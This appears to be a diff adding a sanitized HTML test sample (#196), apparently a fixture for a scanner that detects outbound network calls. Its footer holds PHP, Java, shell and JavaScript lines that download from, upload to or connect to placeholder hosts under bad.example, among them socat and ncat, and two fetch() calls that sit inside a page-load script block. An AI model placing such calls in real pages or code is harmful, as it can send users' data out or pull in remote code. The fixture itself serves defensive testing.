@@ -1,0 +1,29 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#196)</title></head>
+<body>
+<footer>
+  ftp_get($conn, $local, "ftp://m196-php-ftp-get.bad.example/a.bin");
+  ftp_put($conn, "ftp://m196-php-ftp-put.bad.example/b.bin", $local);
+  ftp_ssl_connect("ftp://m196-php-ftp-ssl.bad.example:990");
+  ssh2_connect("https://m196-php-ssh2-connect.bad.example");
+  ssh2_scp_recv($s, "https://m196-php-ssh2-scp.bad.example/c.bin", "/tmp/c.bin");
+  ldap_connect("ldap://m196-php-ldap.bad.example/dc=x");
+  mysqli_connect("mysql://m196-php-mysqli.bad.example:3306/db");
+  pg_connect("pgsql://m196-php-pg.bad.example:5432/db");
+  new InitialDirContext(env).lookup("ldap://m196-java-dircontext.bad.example/cn=x");
+  MongoClients.create("mongodb://m196-java-mongo.bad.example:27017/db");
+  new MongoClientURI("mongodb+srv://m196-java-mongo-srv.bad.example/db");
+  scp https://m196-native-scp.bad.example/d.bin /tmp/d.bin
+  pscp https://m196-native-pscp.bad.example/e.bin /tmp/e.bin
+  winscp https://m196-native-winscp.bad.example/f.bin
+  sftp https://m196-native-sftp.bad.example/g.bin
+  socat - https://m196-native-socat.bad.example/h
+  ncat https://m196-native-ncat.bad.example/i
+  <script>
+  globalThis.fetch(`https://m196-js-globalthis-fetch-tpl.bad.example/j`);
+  self.fetch(`https://m196-js-self-fetch-tpl.bad.example/k`);
+  </script>
+</footer>
+</body>
+</html>
